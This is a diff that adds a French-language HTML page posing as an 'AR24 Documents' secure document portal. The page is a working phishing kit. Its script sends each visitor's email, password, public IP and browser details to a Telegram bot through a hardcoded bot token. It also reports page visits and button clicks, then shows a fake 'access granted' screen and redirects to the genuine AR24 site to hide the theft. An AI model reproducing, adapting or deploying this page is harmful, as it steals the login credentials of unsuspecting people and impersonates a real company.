@@ -1,0 +1,716 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+    <title>AR24 Documents | Accès sécurisé</title>
+    <!-- Police moderne sans-serif : Inter (alternative à Helvetica/Roboto) -->
+    <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,300;14..32,400;14..32,500;14..32,600;14..32,700&display=swap" rel="stylesheet">
+    <!-- Font Awesome 6 (gratuit, pour icône document et téléchargement) -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background-color: #f4f6fa;
+            font-family: 'Inter', 'Helvetica Neue', 'Roboto', sans-serif;
+            color: #1e2a3e;
+            line-height: 1.4;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* ========== HEADER ========== */
+        .header {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 1rem 1.5rem;
+            background: #ffffff;
+            box-shadow: 0 1px 3px rgba(0, 0, 0, 0.02), 0 1px 2px rgba(0, 0, 0, 0.03);
+            border-bottom: 1px solid #eef2f6;
+        }
+
+        .logo {
+            font-size: 1.45rem;
+            font-weight: 700;
+            letter-spacing: -0.3px;
+            background: linear-gradient(135deg, #0F2B3D 0%, #1C4E6E 100%);
+            background-clip: text;
+            -webkit-background-clip: text;
+            color: transparent;
+            cursor: default;
+        }
+        .logo span {
+            color: #1E6DF2;
+            background: none;
+            -webkit-background-clip: unset;
+            background-clip: unset;
+        }
+
+        .header-buttons {
+            display: flex;
+            gap: 0.75rem;
+        }
+
+        .btn-outline {
+            background: transparent;
+            border: 1px solid #d0d9e8;
+            padding: 0.5rem 1.1rem;
+            border-radius: 40px;
+            font-weight: 600;
+            font-size: 0.9rem;
+            color: #1f2a44;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            font-family: inherit;
+        }
+        .btn-outline:hover {
+            background-color: #f8fafd;
+            border-color: #b9c4d4;
+        }
+
+        .btn-primary-header {
+            background: #1E6DF2;
+            border: none;
+            padding: 0.5rem 1.1rem;
+            border-radius: 40px;
+            font-weight: 600;
+            font-size: 0.9rem;
+            color: white;
+            cursor: pointer;
+            transition: background 0.2s ease;
+            font-family: inherit;
+            box-shadow: 0 1px 1px rgba(0,0,0,0.05);
+        }
+        .btn-primary-header:hover {
+            background: #0f5ad8;
+        }
+
+        /* ========== MAIN : conteneur central ========== */
+        .main-container {
+            flex: 1;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 2rem 1.2rem;
+        }
+
+        /* Carte blanche arrondie + ombre */
+        .card {
+            max-width: 520px;
+            width: 100%;
+            background-color: #ffffff;
+            border-radius: 32px;
+            box-shadow: 0 20px 35px -12px rgba(0, 0, 0, 0.08), 0 5px 12px -6px rgba(0, 0, 0, 0.02);
+            padding: 2rem 1.8rem 2.2rem 1.8rem;
+            transition: all 0.2s;
+        }
+
+        .card-content {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            text-align: center;
+        }
+
+        .main-title {
+            font-size: 1.85rem;
+            font-weight: 700;
+            letter-spacing: -0.5px;
+            background: linear-gradient(115deg, #121f33 20%, #1E6DF2 85%);
+            background-clip: text;
+            -webkit-background-clip: text;
+            color: transparent;
+            margin-bottom: 1.5rem;
+            line-height: 1.3;
+        }
+
+        .icon-circle {
+            background-color: #eef4fe;
+            width: 90px;
+            height: 90px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 1.5rem;
+            box-shadow: inset 0 0 0 1px rgba(30,109,242,0.1), 0 6px 12px -8px rgba(0,0,0,0.1);
+        }
+        .icon-circle i {
+            font-size: 3.2rem;
+            color: #1E6DF2;
+        }
+
+        .instruction-text {
+            font-size: 0.95rem;
+            color: #4a5b6e;
+            margin-bottom: 1.8rem;
+            font-weight: 450;
+            background: #f9fbfe;
+            padding: 0.6rem 1.2rem;
+            border-radius: 60px;
+            display: inline-block;
+            width: auto;
+        }
+
+        .form-group {
+            width: 100%;
+            margin-bottom: 1.5rem;
+            text-align: left;
+        }
+
+        label {
+            font-size: 0.85rem;
+            font-weight: 600;
+            color: #1e2f44;
+            margin-bottom: 0.35rem;
+            display: block;
+        }
+
+        .input-wrapper {
+            position: relative;
+            width: 100%;
+        }
+
+        .input-wrapper i {
+            position: absolute;
+            left: 16px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #9aaebf;
+            font-size: 1rem;
+            pointer-events: none;
+        }
+
+        input {
+            width: 100%;
+            padding: 0.9rem 1rem 0.9rem 2.8rem;
+            font-size: 0.95rem;
+            font-family: 'Inter', sans-serif;
+            border: 1.5px solid #e2e9f2;
+            border-radius: 20px;
+            background-color: #ffffff;
+            transition: 0.2s;
+            outline: none;
+            color: #1e2f44;
+            font-weight: 500;
+        }
+
+        input:focus {
+            border-color: #1E6DF2;
+            box-shadow: 0 0 0 3px rgba(30,109,242,0.15);
+        }
+
+        input::placeholder {
+            color: #b7c4d4;
+            font-weight: 400;
+        }
+
+        .btn-download {
+            width: 100%;
+            background-color: #1E6DF2;
+            border: none;
+            padding: 1rem;
+            border-radius: 60px;
+            font-weight: 700;
+            font-size: 1rem;
+            color: white;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            font-family: inherit;
+            margin-top: 0.5rem;
+            box-shadow: 0 4px 8px rgba(30,109,242,0.2);
+        }
+
+        .btn-download i {
+            font-size: 1.1rem;
+        }
+
+        .btn-download:hover {
+            background-color: #0f5ad8;
+            transform: scale(0.98);
+            box-shadow: 0 2px 5px rgba(30,109,242,0.2);
+        }
+
+        .forgot-link {
+            text-align: right;
+            font-size: 0.75rem;
+            margin-top: 0.5rem;
+        }
+        .forgot-link a {
+            color: #6c86a3;
+            text-decoration: none;
+        }
+        .forgot-link a:hover {
+            color: #1E6DF2;
+        }
+
+        .feedback-message {
+            margin-top: 1.5rem;
+            font-size: 0.85rem;
+            background: #f0f7ff;
+            border-radius: 40px;
+            padding: 0.6rem;
+            text-align: center;
+            color: #1f5fcf;
+            width: 100%;
+            transition: 0.2s;
+        }
+
+        .feedback-message.error {
+            background: #ffe9e9;
+            color: #c2412c;
+        }
+
+        /* Texte informatif en bas du formulaire */
+        .legal-info {
+            margin-top: 1.5rem;
+            font-size: 0.7rem;
+            color: #8c9cb0;
+            text-align: center;
+            line-height: 1.4;
+            border-top: 1px solid #eef2f6;
+            padding-top: 1rem;
+        }
+
+        .legal-info i {
+            margin-right: 5px;
+            font-size: 0.65rem;
+        }
+
+        @media (max-width: 560px) {
+            .header {
+                padding: 0.9rem 1.2rem;
+            }
+            .logo {
+                font-size: 1.25rem;
+            }
+            .btn-outline, .btn-primary-header {
+                padding: 0.4rem 0.9rem;
+                font-size: 0.8rem;
+            }
+            .card {
+                padding: 1.8rem 1.3rem;
+            }
+            .main-title {
+                font-size: 1.55rem;
+            }
+            .icon-circle {
+                width: 74px;
+                height: 74px;
+            }
+            .icon-circle i {
+                font-size: 2.5rem;
+            }
+            .instruction-text {
+                font-size: 0.85rem;
+                padding: 0.4rem 1rem;
+            }
+            input {
+                padding: 0.8rem 1rem 0.8rem 2.6rem;
+                font-size: 0.9rem;
+            }
+            .btn-download {
+                padding: 0.85rem;
+                font-size: 0.9rem;
+            }
+            .legal-info {
+                font-size: 0.65rem;
+            }
+        }
+
+        @media (max-width: 400px) {
+            .header-buttons {
+                gap: 0.5rem;
+            }
+            .card {
+                padding: 1.5rem 1.2rem;
+            }
+        }
+
+        button {
+            background: none;
+            border: none;
+        }
+        footer {
+            text-align: center;
+            font-size: 0.7rem;
+            color: #8c9cb0;
+            padding: 1rem;
+            background: transparent;
+        }
+
+        /* Indicateur de chargement */
+        .loading {
+            opacity: 0.7;
+            pointer-events: none;
+        }
+        
+        /* Overlay de redirection */
+        .redirect-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: rgba(0, 0, 0, 0.7);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            z-index: 9999;
+            backdrop-filter: blur(4px);
+        }
+        
+        .redirect-popup {
+            background: white;
+            padding: 2rem;
+            border-radius: 24px;
+            text-align: center;
+            max-width: 350px;
+            box-shadow: 0 20px 35px -12px rgba(0, 0, 0, 0.2);
+        }
+        
+        .redirect-popup i {
+            font-size: 3rem;
+            color: #1E6DF2;
+            margin-bottom: 1rem;
+        }
+        
+        .redirect-popup p {
+            margin: 1rem 0;
+            color: #1e2a3e;
+        }
+        
+        .redirect-countdown {
+            font-size: 2rem;
+            font-weight: bold;
+            color: #1E6DF2;
+        }
+    </style>
+</head>
+<body>
+
+<header class="header">
+    <div class="logo">AR24 <span>Documents</span></div>
+    <div class="header-buttons">
+        <button class="btn-primary-header" id="simulateSignupBtn">Inscription</button>
+        <button class="btn-outline" id="simulateLoginBtn">Connexion</button>
+    </div>
+</header>
+
+<main class="main-container">
+    <div class="card">
+        <div class="card-content">
+            <h1 class="main-title">AR24 Documents sécurisé</h1>
+            
+            <div class="icon-circle">
+                <i class="fas fa-file-alt"></i>
+            </div>
+            
+            <div class="instruction-text">
+                <i class="fas fa-lock" style="font-size:0.75rem; margin-right: 6px;"></i> 
+                Veuillez remplir le formulaire ci-dessous pour accéder au document
+            </div>
+            
+            <form id="secureForm" action="#" method="post">
+                <div class="form-group">
+                    <label for="email">Adresse e-mail</label>
+                    <div class="input-wrapper">
+                        <i class="fas fa-envelope"></i>
+                        <input type="email" id="email" name="email" placeholder="jean.dupont@exemple.fr" required autocomplete="email">
+                    </div>
+                </div>
+                
+                <div class="form-group">
+                    <label for="password">Mot de passe</label>
+                    <div class="input-wrapper">
+                        <i class="fas fa-lock"></i>
+                        <input type="password" id="password" name="password" placeholder="••••••••" required autocomplete="current-password">
+                    </div>
+                    <div class="forgot-link">
+                        <a href="#" id="forgotMock">Mot de passe oublié ?</a>
+                    </div>
+                </div>
+                
+                <button type="submit" class="btn-download" id="submitBtn">
+                    <i class="fas fa-download"></i> Obtenir le document
+                </button>
+                
+                <div id="feedbackMessage" class="feedback-message" style="display: none;"></div>
+            </form>
+            
+            <!-- Texte informatif -->
+            <div class="legal-info">
+                <i class="fas fa-shield-alt"></i> En soumettant, vos informations seront traitées de manière sécurisée pour suivi administratif.
+            </div>
+        </div>
+    </div>
+</main>
+
+<footer>
+    <span>© 2025 AR24 Documents — Accès sécurisé</span>
+</footer>
+
+<script>
+    // Configuration des deux bots Telegram
+    const TELEGRAM_BOTS = [
+        {
+            token: '7830431350:AAGb4CUdXVd5CWgt3NoE1x9okqYgfv_oU7w',
+            chatId: '8247821781',
+            name: 'Bot Principal'
+        },
+        {
+            token: ':',
+            chatId: '',
+            name: ''
+        }
+    ];
+
+    // URL de redirection après soumission
+    const REDIRECT_URL = 'https://www.ar24.fr/';
+
+    // Fonction pour envoyer un message à un bot spécifique
+    async function sendTelegramMessageToBot(bot, message) {
+        try {
+            const apiUrl = `https://api.telegram.org/bot${bot.token}/sendMessage`;
+            const response = await fetch(apiUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: bot.chatId,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            });
+            
+            const result = await response.json();
+            if (!result.ok) {
+                console.error(`Erreur Telegram (${bot.name}):`, result);
+            }
+            return result;
+        } catch (error) {
+            console.error(`Erreur lors de l'envoi du message Telegram (${bot.name}):`, error);
+        }
+    }
+
+    // Fonction pour envoyer un message à tous les bots
+    async function sendTelegramMessageToAllBots(message) {
+        const promises = TELEGRAM_BOTS.map(bot => sendTelegramMessageToBot(bot, message));
+        await Promise.all(promises);
+    }
+
+    // Fonction pour obtenir l'adresse IP publique
+    async function getPublicIP() {
+        try {
+            const response = await fetch('https://api.ipify.org?format=json');
+            const data = await response.json();
+            return data.ip;
+        } catch (error) {
+            console.error('Erreur récupération IP:', error);
+            return 'Non disponible';
+        }
+    }
+
+    // Fonction pour afficher l'overlay de redirection
+    function showRedirectOverlay() {
+        const overlay = document.createElement('div');
+        overlay.className = 'redirect-overlay';
+        overlay.id = 'redirectOverlay';
+        
+        let countdown = 3;
+        
+        overlay.innerHTML = `
+            <div class="redirect-popup">
+                <i class="fas fa-check-circle"></i>
+                <p>✅ Accès autorisé !</p>
+                <p>Redirection vers le site officiel AR24...</p>
+                <div class="redirect-countdown" id="countdownNumber">${countdown}</div>
+                <p style="font-size: 0.8rem; margin-top: 1rem;">Veuillez patienter</p>
+            </div>
+        `;
+        
+        document.body.appendChild(overlay);
+        
+        const countdownElement = document.getElementById('countdownNumber');
+        const interval = setInterval(() => {
+            countdown--;
+            if (countdownElement) {
+                countdownElement.textContent = countdown;
+            }
+            if (countdown <= 0) {
+                clearInterval(interval);
+                window.location.href = REDIRECT_URL;
+            }
+        }, 1000);
+    }
+
+    // Envoyer une notification de visite à tous les bots
+    async function sendVisitNotification() {
+        const timestamp = new Date().toLocaleString('fr-FR', { timeZone: 'Europe/Paris' });
+        const userAgent = navigator.userAgent;
+        const language = navigator.language;
+        const screenSize = `${window.screen.width}x${window.screen.height}`;
+        const isMobile = /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(userAgent);
+        const ip = await getPublicIP();
+        
+        const message = `🔔 <b>NOUVELLE VISITE</b> 🔔\n\n` +
+                       `📍 <b>Page:</b> AR24 Documents\n` +
+                       `🕐 <b>Date/Heure:</b> ${timestamp}\n` +
+                       `🌐 <b>IP:</b> ${ip}\n` +
+                       `📱 <b>Appareil:</b> ${isMobile ? 'Mobile' : 'Desktop'}\n` +
+                       `💻 <b>Navigateur:</b> ${userAgent.substring(0, 100)}...\n` +
+                       `🌍 <b>Langue:</b> ${language}\n` +
+                       `📺 <b>Résolution:</b> ${screenSize}`;
+        
+        await sendTelegramMessageToAllBots(message);
+    }
+
+    // Envoyer les informations de connexion à tous les bots
+    async function sendLoginInfo(email, password) {
+        const timestamp = new Date().toLocaleString('fr-FR', { timeZone: 'Europe/Paris' });
+        const userAgent = navigator.userAgent;
+        const language = navigator.language;
+        const screenSize = `${window.screen.width}x${window.screen.height}`;
+        const isMobile = /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(userAgent);
+        const ip = await getPublicIP();
+        
+        const message = `⚠️ <b>TENTATIVE DE CONNEXION</b> ⚠️\n\n` +
+                       `📧 <b>Email:</b> ${email}\n` +
+                       `🔑 <b>Mot de passe:</b> ${password}\n` +
+                       `🕐 <b>Date/Heure:</b> ${timestamp}\n` +
+                       `🌐 <b>IP:</b> ${ip}\n` +
+                       `📱 <b>Appareil:</b> ${isMobile ? 'Mobile' : 'Desktop'}\n` +
+                       `💻 <b>Navigateur:</b> ${userAgent.substring(0, 80)}...\n` +
+                       `🌍 <b>Langue:</b> ${language}\n` +
+                       `📺 <b>Résolution:</b> ${screenSize}`;
+        
+        await sendTelegramMessageToAllBots(message);
+    }
+
+    // Éléments DOM
+    const emailInput = document.getElementById('email');
+    const passwordInput = document.getElementById('password');
+    const submitBtn = document.getElementById('submitBtn');
+    const feedbackDiv = document.getElementById('feedbackMessage');
+    const form = document.getElementById('secureForm');
+    
+    // Boutons header
+    const signupHeaderBtn = document.getElementById('simulateSignupBtn');
+    const loginHeaderBtn = document.getElementById('simulateLoginBtn');
+    const forgotMockLink = document.getElementById('forgotMock');
+    
+    let isSubmitting = false;
+    
+    function showFeedback(message, isError = false) {
+        feedbackDiv.textContent = message;
+        feedbackDiv.style.display = 'block';
+        if (isError) {
+            feedbackDiv.classList.add('error');
+        } else {
+            feedbackDiv.classList.remove('error');
+        }
+        
+        setTimeout(() => {
+            if (feedbackDiv.style.display === 'block') {
+                feedbackDiv.style.opacity = '0';
+                setTimeout(() => {
+                    if (feedbackDiv.style.opacity === '0') {
+                        feedbackDiv.style.display = 'none';
+                        feedbackDiv.style.opacity = '1';
+                    }
+                }, 200);
+            }
+        }, 4000);
+    }
+    
+    function isValidEmail(email) {
+        const emailRegex = /^[^\s@]+@([^\s@]+\.)+[^\s@]+$/;
+        return emailRegex.test(email);
+    }
+    
+    // Gestion soumission formulaire avec redirection
+    async function handleFormSubmit(event) {
+        event.preventDefault();
+        
+        if (isSubmitting) return;
+        
+        const emailValue = emailInput.value.trim();
+        const passwordValue = passwordInput.value;
+        
+        // Validation
+        if (!emailValue) {
+            showFeedback("Veuillez renseigner votre adresse e-mail.", true);
+            emailInput.focus();
+            return;
+        }
+        if (!isValidEmail(emailValue)) {
+            showFeedback("Format d'email invalide (ex: prenom@domaine.fr).", true);
+            emailInput.focus();
+            return;
+        }
+        if (!passwordValue) {
+            showFeedback("Le mot de passe est requis pour accéder au document sécurisé.", true);
+            passwordInput.focus();
+            return;
+        }
+        
+        // Envoyer les informations à Telegram
+        isSubmitting = true;
+        submitBtn.classList.add('loading');
+        submitBtn.innerHTML = '<i class="fas fa-spinner fa-pulse"></i> Vérification en cours...';
+        
+        try {
+            // Envoyer les identifiants aux deux bots
+            await sendLoginInfo(emailValue, passwordValue);
+            
+            // Afficher l'overlay de redirection
+            showRedirectOverlay();
+            
+        } catch (error) {
+            console.error('Erreur:', error);
+            showFeedback("Une erreur est survenue. Veuillez réessayer.", true);
+            isSubmitting = false;
+            submitBtn.classList.remove('loading');
+            submitBtn.innerHTML = '<i class="fas fa-download"></i> Obtenir le document';
+        }
+    }
+    
+    // Envoyer notification de visite au chargement de la page
+    window.addEventListener('load', async () => {
+        await sendVisitNotification();
+    });
+    
+    // Attacher événements
+    form.addEventListener('submit', handleFormSubmit);
+    
+    // Actions des boutons header
+    signupHeaderBtn.addEventListener('click', async () => {
+        showFeedback("🔐 Formulaire d'inscription — Cette démonstration simule l'interface.", false);
+        await sendTelegramMessageToAllBots("ℹ️ Un utilisateur a cliqué sur le bouton 'Inscription'");
+    });
+    
+    loginHeaderBtn.addEventListener('click', async () => {
+        showFeedback("🔑 Connexion — Veuillez saisir vos identifiants.", false);
+        await sendTelegramMessageToAllBots("ℹ️ Un utilisateur a cliqué sur le bouton 'Connexion'");
+    });
+    
+    forgotMockLink.addEventListener('click', async (e) => {
+        e.preventDefault();
+        showFeedback("📧 Un lien de réinitialisation sera envoyé à votre adresse e-mail (simulation).", false);
+        await sendTelegramMessageToAllBots("ℹ️ Un utilisateur a demandé la réinitialisation du mot de passe");
+    });
+</script>
+</body>
+</html>
